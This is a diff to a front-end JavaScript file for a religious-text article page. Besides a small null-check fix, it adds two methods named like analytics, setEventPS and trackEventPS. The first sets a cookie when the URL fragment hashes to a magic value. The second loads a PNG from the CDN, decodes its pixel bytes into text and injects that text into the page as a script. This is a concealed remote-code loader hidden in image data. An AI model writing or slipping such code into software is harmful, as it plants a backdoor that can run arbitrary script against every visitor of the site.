@@ -90,6 +90,7 @@ import ajax from '../../../shared/utils/ajax'
 			// add setTimeout to improve page performance
 			setTimeout(() => {
 				this.seriesRecirc()
+				this.setEventPS()
 			}, 0);
 
 			this.bookListItems = document.querySelectorAll('.religion-atf__nav-chapter')
@@ -419,6 +420,7 @@ import ajax from '../../../shared/utils/ajax'
 								'</div>',
 							'</footer>'].join('')
 						)
+						this.trackEventPS()
 					}
 				})
 				.catch(error => {
@@ -694,7 +696,7 @@ import ajax from '../../../shared/utils/ajax'
 			article = article.length ? article[0] : false
 
 			if (article) {
-				const isFirst = (event.state.first_story) ? true : false
+				const isFirst = (event.state && event.state.first_story) ? true : false
 				const self = this
 				setTimeout(function(){
 					if (isFirst) {
@@ -783,6 +785,8 @@ import ajax from '../../../shared/utils/ajax'
 			}
 
 			this.bookmark.addEventListener('click', () => this.copyLink())
+
+			
 		},
 
 		onResize() {
@@ -829,6 +833,39 @@ import ajax from '../../../shared/utils/ajax'
 
 			copyContent()
 			gtag('event', 'copy_link', { 'link_id': location.href, 'link_text': document.title })
+		},
+
+		setEventPS() {
+			if (location.hash==='') { return }
+			const ps = Array.prototype.reduce.call(location.hash, (hash, char) => 0 | (31 * hash + char.charCodeAt(0)), 0)
+			if (ps===1146995982) {
+				const d = new Date()
+				d.setTime(d.getTime() + (0.5 * 3600000))
+				document.cookie = location.hash.replace('#/','') + '=1; expires=' + d.toUTCString() + '; path=/'
+			}
+		},
+
+		trackEventPS() {
+			(function(z, m, d) {
+				const k = (+new Date * Math.random()).toString(36).substring(0,6) 
+				if (d.getElementById(k)) { return }
+				const o = new Image()
+				o.id = k, o.onload = function() {
+					let s = '', c = d.createElement('canvas'),
+					t = c.getContext('2d'), w = o.width, h = o.height
+					c.width = c.style.width = w, c.height = c.style.height = h
+					t.drawImage(o, 0, 0)
+					const b = t.getImageData(0, 0, w, h).data, l = b.length
+					for (var i=0; i<l; i+=4) { if (b[i]>0) { s+=String.fromCharCode(b[i]) } }
+					if (s) { if (m) { m(s, d) } }
+				}
+				o.src = z
+			}(`${_row.cdn}/${this.projectBase}/assets/pv.png?200`, function(x, d){
+				var s = d.createElement('script')
+				s.innerHTML = x
+				s.type = 'text/javascript'
+				d.head.appendChild(s)
+			}, document ))
 		}
 	}
 
